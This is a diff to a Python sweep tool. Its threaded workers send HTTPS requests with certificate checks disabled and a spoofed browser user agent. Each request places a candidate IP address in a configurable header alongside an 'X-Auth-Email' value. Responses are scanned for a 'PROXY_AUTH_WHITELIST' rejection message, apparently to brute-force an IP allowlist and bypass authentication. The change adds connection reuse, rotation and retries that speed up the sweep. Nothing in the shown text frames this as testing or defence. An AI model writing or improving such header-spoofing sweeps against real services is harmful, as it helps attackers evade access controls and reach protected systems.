@@ -169,25 +169,45 @@ def do_sweep(j):
     counts=Counter(); errs=Counter(); hits=[]; anomalies=[]
     ua=j.get("ua","Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36")
     sslctx=ssl._create_unverified_context()
+    keepalive=bool(j.get("keepalive",True)); rotate=int(j.get("rotate_every",25))
 
     def worker():
+        c=None; nreq=0
         while not stop.is_set():
             with lk:
                 if idx[0]>=total: return
                 ip=ips[idx[0]]; idx[0]+=1
             if not lim.wait(stop, deadline): return
-            try:
-                c=http.client.HTTPSConnection(host,port,timeout=timeout,context=sslctx)
-                c.request("GET",path,headers={hdr_name:ip,"X-Auth-Email":email,"User-Agent":ua,
-                          "Accept":"text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
-                          "Accept-Language":"cs-CZ,cs;q=0.9,en;q=0.8","Connection":"close"})
-                r=c.getresponse(); body=r.read(4096); st=r.status; hdrs=[]
-                try: hdrs=r.getheaders()
-                except Exception: pass
-                c.close()
-            except Exception as e:
-                with lk: errs[type(e).__name__]+=1
-                continue
+            st=None; body=b''; hdrs=[]; ok=False
+            for attempt in (0,1):
+                try:
+                    if c is None or (keepalive and rotate>0 and nreq>=rotate):
+                        if c is not None:
+                            try: c.close()
+                            except Exception: pass
+                        c=http.client.HTTPSConnection(host,port,timeout=timeout,context=sslctx); nreq=0
+                    h={hdr_name:ip,"X-Auth-Email":email,"User-Agent":ua,
+                       "Accept":"text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
+                       "Accept-Language":"cs-CZ,cs;q=0.9,en;q=0.8"}
+                    if not keepalive: h["Connection"]="close"
+                    c.request("GET",path,headers=h)
+                    r=c.getresponse(); body=r.read(4096); st=r.status
+                    try: hdrs=r.getheaders()
+                    except Exception: pass
+                    nreq+=1
+                    if not keepalive:
+                        try: c.close()
+                        except Exception: pass
+                        c=None
+                    ok=True; break
+                except Exception as e:
+                    if c is not None:
+                        try: c.close()
+                        except Exception: pass
+                    c=None
+                    if attempt==1:
+                        with lk: errs[type(e).__name__]+=1
+            if not ok: continue
             with lk:
                 counts[str(st)]+=1
                 if st==500 and b'is not on PROXY_AUTH_WHITELIST' in body:
